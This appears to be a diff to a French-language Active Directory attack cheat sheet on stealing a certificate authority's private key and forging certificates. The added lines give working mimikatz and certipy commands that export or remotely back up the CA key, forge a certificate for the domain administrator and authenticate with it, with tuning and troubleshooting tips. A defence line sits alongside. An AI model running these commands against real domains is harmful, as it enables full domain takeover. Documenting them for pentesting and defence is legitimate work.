@@ -40,5 +40,7 @@ sections:
       - "**Parade** : HSM ou isolation de la clé, admins locaux du serveur CA restreints, sauvegardes de la CA protégées."
   - titre: Outils
     points:
-      - "mimikatz `crypto::certificates /export` (sur le serveur CA, en SYSTEM)."
-      - "`certipy forge -ca-pfx REDFISH-CA.pfx -upn administrateur -domain domaine.local` puis `certipy auth`."
+
+      - "Sur le serveur CA en SYSTEM : mimikatz `crypto::certificates /export` (magasin machine) — ou à distance avec les droits : `certipy ca -u administrateur@domaine.lab -p mdp -target ca01.domaine.lab -config 'ca01.domaine.lab\\REDFISH-CA' -backup`. Le PFX de la CA est le butin."
+      - "`certipy forge -ca-pfx REDFISH-CA.pfx -upn administrateur@domaine.lab -sid S-1-5-21-…-500 -crl ldap:///` — `-template User`, `-subject`, `-serial` pour affiner ; sans `-crl`, l'authentification peut échouer (`KDC_ERROR_CLIENT_NOT_TRUSTED`)."
+      - "`certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10` — `-kirbi` pour un ticket Windows, `-ldap-shell` avec un certificat `dc01.domaine.lab`."
